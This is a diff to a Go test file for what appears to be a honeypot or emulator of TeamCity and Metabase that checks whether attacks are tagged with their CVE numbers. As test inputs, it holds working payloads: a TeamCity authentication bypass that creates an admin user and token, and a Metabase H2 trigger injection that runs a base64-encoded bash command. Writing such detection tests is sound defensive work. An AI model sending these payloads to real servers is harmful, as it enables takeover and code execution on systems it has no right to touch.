@@ -33,6 +33,7 @@ func TestTeamCity(t *testing.T) {
 	b.check(b.get("/hax?jsp=/app/rest/server;.jsp"), 200, "application/xml", "<server version", "internalId", "buildNumber")
 	b.check(b.do("POST", "/hax?jsp=/app/rest/users;.jsp", `{"username":"zq7","password":"Mine!8","email":"a@example.com","roles":{"role":[{"roleId":"SYSTEM_ADMIN","scope":"g"}]}}`, js...), 200, `username="zq7"`, "SYSTEM_ADMIN")
 	b.check(b.get("/app/rest/users", basicAuth("zq7", "Mine!8")...), 200, "zq7")
+	b.check(b.do("POST", "/hax?jsp=/app/rest/users;.jsp", `{"username":"zq7","password":"Other!8"}`, js...), 400, "already exists")
 	r := b.check(b.do("POST", "/hax?jsp=/app/rest/users/id:1/tokens/zq;.jsp", ""), 200, `<token name="zq" creationTime="`)
 	if !r.tagged("CVE-2024-27198") {
 		t.Error("it has no number")
@@ -57,6 +58,10 @@ func TestMetabase(t *testing.T) {
 	}
 	const db = "zip:/app/metabase.jar!/sample-database.db;MODE=MSSQLServer;TRACE_LEVEL_SYSTEM_OUT=1\\;CREATE TRIGGER zq BEFORE SELECT ON INFORMATION_SCHEMA.TABLES AS $$//javascript\njava.lang.Runtime.getRuntime().exec('bash -c {echo,aWQgPiAvdG1wL3px}|{base64,-d}|{bash,-i}')\n$$--=x"
 	b.check(ask("5491c003-41c2-482d-bab4-6e174aa1738c", db), 400, "Token does not match")
+	b.check(b.get("/api/user/current"), 401, "Unauthenticated")
+	in := b.check(b.do("POST", "/api/session", `{"username":"a@example.com","password":"Mine!8"}`, js...), 200)
+	b.check(b.get("/api/user/current", "X-Metabase-Session", b.found(in, `"id":"([0-9a-f]{8}-[0-9a-f-]{27})"`)), 200, `"email":"a@example.com"`, `"is_superuser":true`)
+	b.check(b.get("/api/user/current", "X-Metabase-Session", "5491c003-41c2-482d-bab4-6e174aa1738c"), 401)
 	r := b.check(ask(token, db), 400, "Error creating or initializing trigger")
 	if !r.tagged("CVE-2023-38646") || len(b.commands(r)) == 0 {
 		t.Errorf("recorded as %+v", r.log)
